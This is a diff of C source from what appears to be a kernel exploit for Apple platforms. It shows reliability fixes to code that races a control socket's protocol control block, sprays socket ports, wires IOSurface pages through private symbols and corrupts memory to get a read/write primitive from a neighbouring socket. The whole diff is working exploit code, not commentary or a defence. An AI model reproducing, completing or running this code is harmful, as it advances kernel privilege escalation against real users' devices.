@@ -42,9 +42,6 @@
 #define DS_PROC_PIDFILEPORTSOCKETINFO     3
 
 ds_engine_offsets g_engine_offsets;
-uint64_t ds_race_control_socket_pcb(void) {
-    return g_race.control_socket_pcb;
-}
 static ds_race_shared_t g_shared;
 static pthread_t g_free_thread;
 static bool g_free_thread_started;
@@ -95,6 +92,10 @@ static struct {
     uint64_t success_read_count;
 } g_race;
 
+uint64_t ds_race_control_socket_pcb(void) {
+    return g_race.control_socket_pcb;
+}
+
 // ── IOSurface + __proc_info runtime resolution (round 34) ───────────────
 
 static void (*ds_prefetch_pages)(IOSurfaceRef) = NULL;
@@ -107,7 +108,7 @@ static CFNumberRef ds_cfnum(uint64_t value) {
 static void ds_resolve_private_symbols(void) {
     static dispatch_once_t once;
     dispatch_once(&once, ^{
-        ds_prefetch_pages = (void (*)(void *))dlsym(RTLD_DEFAULT, "IOSurfacePrefetchPages");
+        ds_prefetch_pages = (void (*)(IOSurfaceRef))dlsym(RTLD_DEFAULT, "IOSurfacePrefetchPages");
         if (!ds_prefetch_pages) {
             DS_LOG_ERR("IOSurfacePrefetchPages unavailable — surface pages cannot be wired");
         }
@@ -514,6 +515,12 @@ static int ds_find_and_corrupt(mach_port_t memory_object, mach_vm_offset_t mo_of
         return KERN_FAILURE;
     }
 
+    // The rw socket is the NEXT port in the spray; a full spray would leave no
+    // neighbour — refuse instead of reading past the array.
+    if (control_idx + 1 >= g_race.socket_count) {
+        DS_LOG_ERR("race: control socket is the last sprayed socket — no rw neighbour");
+        return KERN_FAILURE;
+    }
     int control_sock = fileport_makefd(g_race.socket_ports[control_idx]);
     uint8_t probe[32];
     socklen_t probe_len = sizeof(probe);
